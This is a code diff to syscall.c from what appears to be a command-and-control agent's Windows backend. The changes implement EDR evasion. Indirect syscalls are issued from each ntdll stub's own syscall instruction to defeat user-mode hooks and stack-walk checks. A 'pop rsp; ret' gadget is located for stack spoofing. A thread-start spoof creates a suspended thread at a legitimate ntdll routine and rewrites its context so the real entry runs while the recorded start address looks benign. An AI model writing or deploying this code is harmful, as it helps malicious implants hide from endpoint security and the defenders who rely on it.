@@ -2,11 +2,11 @@
  * syscall.c — indirect native calls for the Windows backend.
  *
  * EDR hooks sit on the user-mode ntdll stubs, so calling Nt* directly still
- * lands in the hook. This module reads each stub's service number, finds a
- * `syscall; ret` gadget in an executable section of ntdll, and enters the
- * kernel from that gadget with the caller's arguments. When a stub is hooked
- * (its prelude no longer matches) or no gadget exists, each helper falls back
- * to the corresponding Win32 entry point.
+ * lands in the hook. This module reads each stub's service number and enters
+ * the kernel at that same stub's `syscall; ret` instruction with the caller's
+ * arguments, so the syscall instruction and return address both map to the
+ * export. When a stub is hooked (its prelude no longer matches), each helper
+ * falls back to the corresponding Win32 entry point.
  *
  * Service numbers are build-specific, so nothing here is hard-coded: a stub
  * whose first eight bytes are `4c 8b d1 b8 <u32>` is trusted for its SSN.
@@ -19,6 +19,7 @@
 #include "api.h"
 #include "api_hash.h"
 #include "ndll.h"
+#include "pe_export.h"
 #include "stackspoof.h"
 
 #include <windows.h>
@@ -85,6 +86,10 @@ enum {
   C2_NT_WAIT,
   C2_NT_QUERY_DIR,
   C2_NT_CREATE_THREAD,
+  C2_NT_GET_CONTEXT,
+  C2_NT_SET_CONTEXT,
+  C2_NT_RESUME_THREAD,
+  C2_NT_TERMINATE_THREAD,
   C2_NT_OPEN_TOKEN,
   C2_NT_QUERY_TOKEN,
   C2_NT_DEVICE_IO_CONTROL,
@@ -111,6 +116,10 @@ static const uint32_t g_hashes[C2_NT_COUNT] = {
     C2_HASH_NTWAITFORSINGLEOBJECT,
     C2_HASH_NTQUERYDIRECTORYFILE,
     C2_HASH_NTCREATETHREADEX,
+    C2_HASH_NTGETCONTEXTTHREAD,
+    C2_HASH_NTSETCONTEXTTHREAD,
+    C2_HASH_NTRESUMETHREAD,
+    C2_HASH_NTTERMINATETHREAD,
     C2_HASH_NTOPENPROCESSTOKEN,
     C2_HASH_NTQUERYINFORMATIONTOKEN,
     C2_HASH_NTDEVICEIOCONTROLFILE,
@@ -120,8 +129,9 @@ static const uint32_t g_hashes[C2_NT_COUNT] = {
 static uint32_t g_ssn[C2_NT_COUNT];
 static int g_have[C2_NT_COUNT];
 static uint8_t *g_stub[C2_NT_COUNT];
-static uint8_t *g_gadget;  /* first syscall;ret under the export directory */
-static atomic_int g_state; /* 0 uninitialised, 1 resolving, 2 done */
+static atomic_int g_state;         /* 0 uninitialised, 1 resolving, 2 done */
+static atomic_int g_restore_state; /* 0 uninitialised, 1 resolving, 2 done */
+static void *g_restore_gadget;
 
 static uint32_t load_le32(const uint8_t *p) {
   return (uint32_t)p[0] | ((uint32_t)p[1] << 8) | ((uint32_t)p[2] << 16) |
@@ -134,14 +144,19 @@ static uint32_t load_le32(const uint8_t *p) {
  * address is the stub's own syscall instruction: entering the kernel there
  * leaves the caller's return address inside the export that implements the
  * call, so a stack walk matches the syscall to its function. */
-static int parse_nt_stub(const uint8_t *p, uint32_t *out, uint8_t **stub) {
-  if (p == NULL)
+static int parse_nt_stub(const uint8_t *p, size_t len, uint32_t *out,
+                         uint8_t **stub) {
+  if (p == NULL || len < 40)
     return -1;
   for (int off = 0; off <= 12; off++) {
+    if ((size_t)off + 4 > len)
+      break;
     if (p[off] != 0x4c || p[off + 1] != 0x8b || p[off + 2] != 0xd1 ||
         p[off + 3] != 0xb8)
       continue;
     for (int sys = off + 8; sys <= off + 24; sys++) {
+      if ((size_t)sys + 3 > len)
+        break;
       if (p[sys] == 0x0f && p[sys + 1] == 0x05 && p[sys + 2] == 0xc3) {
         if (out != NULL)
           *out = load_le32(p + off + 4);
@@ -155,34 +170,28 @@ static int parse_nt_stub(const uint8_t *p, uint32_t *out, uint8_t **stub) {
   return -1;
 }
 
-static int stub_in_image(void *ntdll, const uint8_t *p, size_t need) {
+static size_t stub_bytes_in_image(void *ntdll, const uint8_t *p) {
   if (ntdll == NULL || p == NULL)
     return 0;
-  const uint8_t *image = (const uint8_t *)ntdll;
-  const IMAGE_DOS_HEADER *dos = (const IMAGE_DOS_HEADER *)image;
-  if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0)
+  size_t image_size = c2_pe_image_size(ntdll);
+  uintptr_t image = (uintptr_t)ntdll;
+  uintptr_t addr = (uintptr_t)p;
+  if (image_size == 0 || addr < image || addr - image >= image_size)
     return 0;
-  const IMAGE_NT_HEADERS *nt =
-      (const IMAGE_NT_HEADERS *)(image + dos->e_lfanew);
-  if (nt->Signature != IMAGE_NT_SIGNATURE)
-    return 0;
-  size_t image_size = (size_t)nt->OptionalHeader.SizeOfImage;
-  if ((uintptr_t)p < (uintptr_t)image)
-    return 0;
-  size_t off = (size_t)((uintptr_t)p - (uintptr_t)image);
-  return off < image_size && image_size - off >= need;
+  return image_size - (size_t)(addr - image);
 }
 
 static int read_ssn(void *ntdll, uint32_t hash, uint32_t *out, uint8_t **stub) {
   const uint8_t *p = (const uint8_t *)c2_win_module_symbol_hash(ntdll, hash, 0);
-  if (!stub_in_image(ntdll, p, 40))
+  size_t len = stub_bytes_in_image(ntdll, p);
+  if (len < 40)
     return -1;
-  return parse_nt_stub(p, out, stub);
+  return parse_nt_stub(p, len, out, stub);
 }
 
-/* Whether ntdll's image pages still come from its file. A module loaded from
- * memory has no file behind its pages, and a return address into it resolves
- * to no module on disk for the tools that classify stack frames. */
+/* Whether a module's image pages still come from its file. A module loaded
+ * from memory has no file behind its pages, and a return address into it
+ * resolves to no module on disk for the tools that classify stack frames. */
 static int image_backed_from_disk(void *module) {
   MEMORY_BASIC_INFORMATION mbi;
   if (module == NULL || c2_wa.virtual_query == NULL)
@@ -192,63 +201,48 @@ static int image_backed_from_disk(void *module) {
   return mbi.Type == MEM_IMAGE;
 }
 
-static uint8_t *find_syscall_gadget(void *ntdll) {
-#if defined(_M_X64) || defined(__x86_64__)
-  if (ntdll == NULL)
+/* Locate a byte pattern in an executable section of a loaded PE image. */
+static void *find_exec_pattern(void *module, const uint8_t *pattern,
+                               size_t pattern_len) {
+  if (module == NULL || pattern == NULL || pattern_len == 0)
     return NULL;
-  const uint8_t *image = (const uint8_t *)ntdll;
+  const uint8_t *image = (const uint8_t *)module;
+  size_t image_size = c2_pe_image_size(module);
+  if (image_size == 0)
+    return NULL;
   const IMAGE_DOS_HEADER *dos = (const IMAGE_DOS_HEADER *)image;
   if (dos->e_magic != IMAGE_DOS_SIGNATURE || dos->e_lfanew <= 0)
     return NULL;
-  const IMAGE_NT_HEADERS *nt =
-      (const IMAGE_NT_HEADERS *)(image + dos->e_lfanew);
+  size_t nt_off = (size_t)dos->e_lfanew;
+  if (nt_off > image_size || image_size - nt_off < sizeof(IMAGE_NT_HEADERS))
+    return NULL;
+  const IMAGE_NT_HEADERS *nt = (const IMAGE_NT_HEADERS *)(image + nt_off);
   if (nt->Signature != IMAGE_NT_SIGNATURE)
     return NULL;
-  uint32_t image_size = nt->OptionalHeader.SizeOfImage;
-  const IMAGE_DATA_DIRECTORY *dir =
-      &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
-  if (dir->VirtualAddress == 0 || dir->Size < sizeof(IMAGE_EXPORT_DIRECTORY) ||
-      dir->VirtualAddress >= image_size ||
-      image_size - dir->VirtualAddress < sizeof(IMAGE_EXPORT_DIRECTORY))
+  size_t sections_off = nt_off + offsetof(IMAGE_NT_HEADERS, OptionalHeader) +
+                        (size_t)nt->FileHeader.SizeOfOptionalHeader;
+  size_t count = nt->FileHeader.NumberOfSections;
+  if (sections_off > image_size ||
+      count > (image_size - sections_off) / sizeof(IMAGE_SECTION_HEADER))
     return NULL;
-  const IMAGE_EXPORT_DIRECTORY *exp =
-      (const IMAGE_EXPORT_DIRECTORY *)(image + dir->VirtualAddress);
-  if (exp->NumberOfNames == 0 || exp->NumberOfFunctions == 0)
-    return NULL;
-  const uint16_t *ordinals =
-      (const uint16_t *)(image + exp->AddressOfNameOrdinals);
-  const uint32_t *functions =
-      (const uint32_t *)(image + exp->AddressOfFunctions);
-  for (uint32_t i = 0; i < exp->NumberOfNames; i++) {
-    if (ordinals[i] >= exp->NumberOfFunctions)
+  const IMAGE_SECTION_HEADER *sections =
+      (const IMAGE_SECTION_HEADER *)(image + sections_off);
+  for (size_t i = 0; i < count; i++) {
+    if ((sections[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) == 0)
       continue;
-    uint32_t rva = functions[ordinals[i]];
-    if (rva == 0 || rva >= image_size || image_size - rva < 40)
+    size_t va = (size_t)sections[i].VirtualAddress;
+    size_t len = (size_t)sections[i].Misc.VirtualSize;
+    if (len == 0)
+      len = (size_t)sections[i].SizeOfRawData;
+    if (va > image_size || len > image_size - va || len < pattern_len)
       continue;
-    const uint8_t *p = image + rva;
-    uint8_t *syscall = NULL;
-    if (parse_nt_stub(p, NULL, &syscall) == 0)
-      return syscall;
+    const uint8_t *p = image + va;
+    for (size_t j = 0; j + pattern_len <= len; j++) {
+      if (memcmp(p + j, pattern, pattern_len) == 0)
+        return (void *)(p + j);
+    }
   }
-#else
-  (void)ntdll;
-#endif
   return NULL;
-}
-
-/* Prefer the call's own stub syscall so a stack walk matches the syscall to
- * the export being called. A memory-mapped ntdll has no file behind its pages,
- * so there a return address into a stub resolves to no module and the shared
- * gadget is worse than the stub. */
-static uint8_t *stub_gadget(int which, void *ntdll) {
-  uint8_t *own = NULL;
-  if (which >= 0 && which < C2_NT_COUNT)
-    own = g_stub[which];
-  if (own != NULL && image_backed_from_disk(ntdll))
-    return own;
-  if (g_gadget == NULL)
-    g_gadget = find_syscall_gadget(ntdll);
-  return g_gadget;
 }
 
 int c2_win_syscall_init(void) {
@@ -265,7 +259,6 @@ int c2_win_syscall_init(void) {
 
   void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
   if (ntdll != NULL) {
-    g_gadget = find_syscall_gadget(ntdll);
     g_rtl_path_status = (c2_rtl_path_status_fn)c2_win_module_symbol_hash(
         ntdll, C2_HASH_RTLDOSPATHNAMETONTPATHNAME_U_WITHSTATUS, 0);
     g_rtl_path = (c2_rtl_path_fn)c2_win_module_symbol_hash(
@@ -276,6 +269,50 @@ int c2_win_syscall_init(void) {
       g_have[i] = read_ssn(ntdll, g_hashes[i], &g_ssn[i], &g_stub[i]) == 0;
   }
   atomic_store_explicit(&g_state, 2, memory_order_release);
+  return 0;
+}
+
+void *c2_win_syscall_restore_gadget(void) {
+  static const uint8_t pattern[] = {0x5c, 0xc3}; /* pop rsp; ret */
+  int s = atomic_load_explicit(&g_restore_state, memory_order_acquire);
+  if (s == 2)
+    return g_restore_gadget;
+  int expected = 0;
+  if (!atomic_compare_exchange_strong_explicit(&g_restore_state, &expected, 1,
+                                               memory_order_acq_rel,
+                                               memory_order_acquire)) {
+    while ((s = atomic_load_explicit(&g_restore_state, memory_order_acquire)) ==
+           1)
+      ;
+    return s == 2 ? g_restore_gadget : NULL;
+  }
+  g_restore_gadget = find_exec_pattern(
+      c2_win_module_find_hash(C2_HASH_MOD_NTDLL), pattern, sizeof(pattern));
+  if (g_restore_gadget == NULL) {
+    g_restore_gadget =
+        find_exec_pattern(c2_win_module_find_hash(C2_HASH_MOD_KERNEL32),
+                          pattern, sizeof(pattern));
+  }
+  atomic_store_explicit(&g_restore_state, 2, memory_order_release);
+  return g_restore_gadget;
+}
+
+int c2_win_syscall_lookup(uint32_t hash, uint32_t *ssn, void **rip) {
+  if (hash == 0 || ssn == NULL || rip == NULL)
+    return -1;
+  *ssn = 0;
+  *rip = NULL;
+  if (c2_win_syscall_init() != 0)
+    return -1;
+  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
+  if (ntdll == NULL)
+    return -1;
+  uint32_t number = 0;
+  uint8_t *stub = NULL;
+  if (read_ssn(ntdll, hash, &number, &stub) != 0 || stub == NULL)
+    return -1;
+  *ssn = number;
+  *rip = stub;
   return 0;
 }
 
@@ -292,12 +329,10 @@ int c2_win_syscall_ready(void) {
 }
 
 static uint32_t invoke(int which, const uint64_t *args, uint32_t nargs) {
-  uint8_t *gadget;
-  if (!g_have[which] || g_stub[which] == NULL)
+  if (which < 0 || which >= C2_NT_COUNT || !g_have[which] ||
+      g_stub[which] == NULL)
     return 0xc0000001u; /* STATUS_UNSUCCESSFUL */
-  gadget = stub_gadget(which, c2_win_module_find_hash(C2_HASH_MOD_NTDLL));
-  if (gadget == NULL)
-    return 0xc0000001u;
+  uint8_t *gadget = g_stub[which];
 #if defined(_M_X64) || defined(__x86_64__)
 #if defined(C2_AGENT_STACKSPOOF) && C2_AGENT_STACKSPOOF
   /* The desync frame exists to replace a return address into memory with no
@@ -1043,12 +1078,100 @@ done:
   return rc;
 }
 
+#if defined(_M_X64) || defined(__x86_64__)
+/* The recorded start address is a legitimate ntdll routine; the initial
+ * context at RtlUserThreadStart is rewritten to enter the real thread entry.
+ * A suspended NtCreateThreadEx has Rip=RtlUserThreadStart and Rcx=StartRoutine,
+ * so changing Rcx/Rdx before NtResumeThread leaves the kernel-visible start
+ * address in ntdll while running start(arg) through the normal thread
+ * startup stack. */
+static int thread_context_call(int which, HANDLE thread, CONTEXT *ctx) {
+  uint64_t args[2] = {(uint64_t)(uintptr_t)thread, (uint64_t)(uintptr_t)ctx};
+  return invoke(which, args, 2) == 0 ? 0 : -1;
+}
+
+static int resume_spoofed_thread(HANDLE thread) {
+  ULONG previous = 0;
+  uint64_t args[2] = {(uint64_t)(uintptr_t)thread,
+                      (uint64_t)(uintptr_t)&previous};
+  return invoke(C2_NT_RESUME_THREAD, args, 2) == 0 ? 0 : -1;
+}
+
+static void discard_spoofed_thread(HANDLE thread) {
+  uint64_t args[2] = {(uint64_t)(uintptr_t)thread, 0};
+  (void)invoke(C2_NT_TERMINATE_THREAD, args, 2);
+  (void)c2_win_close_handle(thread);
+}
+
+static HANDLE create_spoofed_thread(LPTHREAD_START_ROUTINE start, LPVOID arg,
+                                    SIZE_T stack) {
+  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
+  if (ntdll == NULL)
+    return NULL;
+  void *spoof =
+      c2_win_module_symbol_hash(ntdll, C2_HASH_TPRELEASECLEANUPGROUPMEMBERS, 0);
+  void *rtl_start =
+      c2_win_module_symbol_hash(ntdll, C2_HASH_RTLUSERTHREADSTART, 0);
+  if (spoof == NULL || rtl_start == NULL)
+    return NULL;
+
+  HANDLE thread = NULL;
+  uint64_t args[11] = {
+      (uint64_t)(uintptr_t)&thread,
+      0x1fffffu, /* THREAD_ALL_ACCESS */
+      0,
+      (uint64_t)(uintptr_t)(HANDLE)-1,
+      (uint64_t)(uintptr_t)spoof,
+      (uint64_t)(uintptr_t)arg,
+      1, /* THREAD_CREATE_FLAGS_CREATE_SUSPENDED */
+      0,
+      0,
+      (uint64_t)stack,
+      0,
+  };
+  if (invoke(C2_NT_CREATE_THREAD, args, 11) != 0 || thread == NULL)
+    return NULL;
+
+  CONTEXT ctx;
+  memset(&ctx, 0, sizeof(ctx));
+  ctx.ContextFlags = CONTEXT_CONTROL | CONTEXT_INTEGER;
+  if (thread_context_call(C2_NT_GET_CONTEXT, thread, &ctx) != 0 ||
+      ctx.Rip != (DWORD64)(uintptr_t)rtl_start ||
+      ctx.Rcx != (DWORD64)(uintptr_t)spoof) {
+    discard_spoofed_thread(thread);
+    return NULL;
+  }
+  ctx.Rcx = (DWORD64)(uintptr_t)start;
+  ctx.Rdx = (DWORD64)(uintptr_t)arg;
+  ctx.ContextFlags = CONTEXT_CONTROL | CONTEXT_INTEGER;
+  if (thread_context_call(C2_NT_SET_CONTEXT, thread, &ctx) != 0 ||
+      resume_spoofed_thread(thread) != 0) {
+    discard_spoofed_thread(thread);
+    return NULL;
+  }
+  return thread;
+}
+#endif
+
 HANDLE c2_win_create_thread(LPSECURITY_ATTRIBUTES security, SIZE_T stack,
                             LPTHREAD_START_ROUTINE start, LPVOID arg,
                             DWORD flags, LPDWORD thread_id) {
-  if (security != NULL || start == NULL || flags != 0 || thread_id != NULL ||
-      !g_have[C2_NT_CREATE_THREAD] || g_stub[C2_NT_CREATE_THREAD] == NULL)
+  if (security != NULL || start == NULL || flags != 0 || thread_id != NULL)
     return c2_wa.create_thread(security, stack, start, arg, flags, thread_id);
+  if (!g_have[C2_NT_CREATE_THREAD] || g_stub[C2_NT_CREATE_THREAD] == NULL)
+    return c2_wa.create_thread(security, stack, start, arg, flags, thread_id);
+
+#if defined(_M_X64) || defined(__x86_64__)
+  if (g_have[C2_NT_GET_CONTEXT] && g_have[C2_NT_SET_CONTEXT] &&
+      g_have[C2_NT_RESUME_THREAD] && g_have[C2_NT_TERMINATE_THREAD] &&
+      g_stub[C2_NT_GET_CONTEXT] != NULL && g_stub[C2_NT_SET_CONTEXT] != NULL &&
+      g_stub[C2_NT_RESUME_THREAD] != NULL &&
+      g_stub[C2_NT_TERMINATE_THREAD] != NULL) {
+    HANDLE spoofed = create_spoofed_thread(start, arg, stack);
+    if (spoofed != NULL)
+      return spoofed;
+  }
+#endif
 
   HANDLE thread = NULL;
   uint64_t args[11] = {
@@ -1064,7 +1187,7 @@ HANDLE c2_win_create_thread(LPSECURITY_ATTRIBUTES security, SIZE_T stack,
       (uint64_t)stack,
       0,
   };
-  if (invoke(C2_NT_CREATE_THREAD, args, 11) != 0)
+  if (invoke(C2_NT_CREATE_THREAD, args, 11) != 0 || thread == NULL)
     return c2_wa.create_thread(security, stack, start, arg, flags, thread_id);
   return thread;
 }
